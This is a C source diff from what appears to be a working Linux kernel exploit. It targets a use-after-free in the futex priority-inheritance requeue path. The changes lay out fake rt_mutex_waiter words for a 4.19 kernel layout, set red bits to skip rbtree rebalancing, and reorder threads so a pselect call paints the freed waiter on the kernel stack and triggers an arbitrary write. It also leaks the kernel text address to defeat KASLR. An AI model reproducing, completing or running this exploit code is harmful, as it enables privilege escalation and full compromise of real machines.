@@ -248,20 +248,21 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
     uint64_t value;
     const char *name;
   } words[] = {
+    /* OUR kernel (shipped.elf) uses the RB-based 4.19 rt_mutex_waiter:
+     * tree_entry{pc,right,left}@0/8/16, pi_tree_entry@24/32/40,
+     * task@48, lock@56, wake_state@64, prio@68, deadline@72.
+     * Verified against mark_wakeup_next_waiter disasm (waiter+56==lock).
+     * pc words carry |1 (red) so erase skips __rb_erase_color rebalance. */
     {0, k40_shape ? k40_parent : 1, "tree_pc"},
     {1, 0, "tree_right"},
     {2, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "tree_left"},
-    {3, FAKE_WAITER_PRIO, "tree_prio"},
-    {4, 0, "tree_deadline"},
-    {5, k40_shape ? k40_parent : SLIDE_LOGGERS_0_1, "pi_pc"},
-    {6, 0, "pi_right"},
-    {7, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "pi_left"},
-    {8, FAKE_WAITER_PRIO, "pi_prio"},
-    {9, 0, "pi_deadline"},
-    {10, SLIDE_INIT_TASK, "task"},
-    {11, (uint64_t)(uintptr_t)fake_lock, "lock"},
-    {12, 3, "wake_state"},
-    {13, 0, "ww_ctx"},
+    {3, k40_shape ? k40_parent : SLIDE_LOGGERS_0_1, "pi_pc"},
+    {4, 0, "pi_right"},
+    {5, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "pi_left"},
+    {6, SLIDE_INIT_TASK, "task"},
+    {7, (uint64_t)(uintptr_t)fake_lock, "lock"},
+    {8, FAKE_WAITER_PRIO, "prio_wake"},
+    {9, 0, "deadline"},
   };
   pr_info("slide fdsets paint_links=%d k40=%d words=%zu\n",
           paint_links, k40_shape, sizeof(words) / sizeof(words[0]));
@@ -534,6 +535,16 @@ static void *slide_bootid_watchdog(void *arg __attribute__((unused))) {
   return NULL;
 }
 
+static long slide_pselect_seconds(void) {
+  static long v = -1;
+  if (v < 0) {
+    const char *s = getenv("SLIDE_PSELECT_SEC");
+    v = (s && *s) ? atol(s) : (long)PSELECT_TIMEOUT_SEC;
+    if (v < 1) v = 1;
+  }
+  return v;
+}
+
 void slide_pselect_stack_copy(void) {
   if (!page_base || !fake_lock || !fake_w0) {
     pr_error("slide pselect missing kernel page base=%016zx lock=%016zx w0=%016zx\n",
@@ -623,7 +634,7 @@ void slide_pselect_stack_copy(void) {
   atomic_store(&slide_consume_last_sched_errno, 0);
 
   struct timespec timeout = {
-    .tv_sec = PSELECT_TIMEOUT_SEC,
+    .tv_sec = slide_pselect_seconds(),
     .tv_nsec = 0,
   };
   struct timespec *timeoutp = &timeout;
@@ -885,13 +896,19 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
            &slide_f_pi_target, 0);
   pr_info("slide waiter tid=%d wait_requeue ret=%ld errno=%d\n",
           tid, wait_ret, errno);
-  /* k40-faithful order: PAINT WINDOW FIRST (pselect parks the waiter
-   * words on this thread's kernel stack), then the UNCONDITIONAL chain
-   * unlock — FUTEX_UNLOCK_PI walks the corrupted chain lock's waiters
-   * tree (still holding the stale waiter) and runs remove_waiter on the
-   * PAINTED words = the S1 write trigger. The port had this skipped on
-   * wait-error AND ordered before the paint (both wrong). */
-  slide_pselect_stack_copy();
+  /* main now runs the pselect window (painting the freed PROXY waiter on
+   * main's stack at T0+ms, while stale pointers are live). This thread
+   * waits out the window, then does the unconditional chain unlock —
+   * FUTEX_UNLOCK_PI walks the corrupted chain tree = the k40 write
+   * trigger. */
+  {
+    for (int waited = 0; !atomic_load(&slide_route_done); waited++) {
+      if (waited >= 120) {
+        break;
+      }
+      usleep(1000);
+    }
+  }
 
   errno = 0;
   {
@@ -899,8 +916,6 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
     pr_info("slide waiter tid=%d unlock chain ret=%ld errno=%d\n",
             tid, unlock_ret, errno);
   }
-
-  atomic_store(&slide_route_done, 1);
 
   for (;;) {
     sleep(1);
@@ -1263,6 +1278,19 @@ uint64_t slide_child_leak_stext(void) {
   long requeue_ret = futex_op(&slide_f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1,
                               &slide_f_pi_target, 0);
   pr_info("slide main cmp_requeue ret=%ld errno=%d\n", requeue_ret, errno);
+
+  /* main=pselect (the original route label): the requeue EDEADLK rollback
+   * frees the PROXY waiter on THIS (main) thread's kernel stack. Main is
+   * running here, so ITS pselect paints that stack while the stale
+   * pointers are still live — the consumer walk during the window then
+   * enters the page via waiter->lock=fake_lock and the fake-waiter erase
+   * fires the write. (Painting the waiter thread's stack was always too
+   * late: its cleanup runs before its own pselect.) */
+  slide_pselect_stack_copy();
+  atomic_store(&slide_route_done, 1);
+
+  /* let the waiter's post-window chain unlock land before the readback */
+  usleep(300000);
 
   for (int waited = 0; !atomic_load(&slide_route_done); waited++) {
     if (waited >= 120) {
